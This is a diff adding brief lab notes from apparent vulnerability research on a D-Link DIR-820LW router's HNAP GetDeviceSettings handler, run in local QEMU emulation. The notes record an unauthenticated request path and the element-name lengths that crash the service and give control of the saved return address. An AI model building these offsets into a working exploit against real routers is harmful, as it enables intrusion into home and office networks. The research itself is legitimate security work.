@@ -1,0 +1,14 @@
+D-Link DIR-820LW REVB 2.03.B01 - HNAP GetDeviceSettings
+Local QEMU MIPS user-mode emulation, vendor hnap binary, lab HTTP bridge.
+
+control  SOAPACTION=GetDeviceSettings, no Cookie  -> 200, settings document returned
+control  SOAPACTION=GetWanSettings,   no Cookie  -> 401 (auth layer present)
+trigger  element name 223 bytes                  -> process crash
+trigger  element name 255 bytes                  -> saved RA slot overwritten
+trigger  element name 264 bytes                  -> saved RA fully controlled
+trigger  element name 300 bytes                  -> pc = ra = 0x41414141
+trigger  element name 1024 bytes                 -> pc = ra = 0x41414141
+body limit: 65507 bytes accepted, 65544 rejected (0x10000 parser cap)
+content-type: text/xml and text/plain parsed; application/xml not parsed
+
+Boundary: local emulation only; no physical device, no WAN-side test.
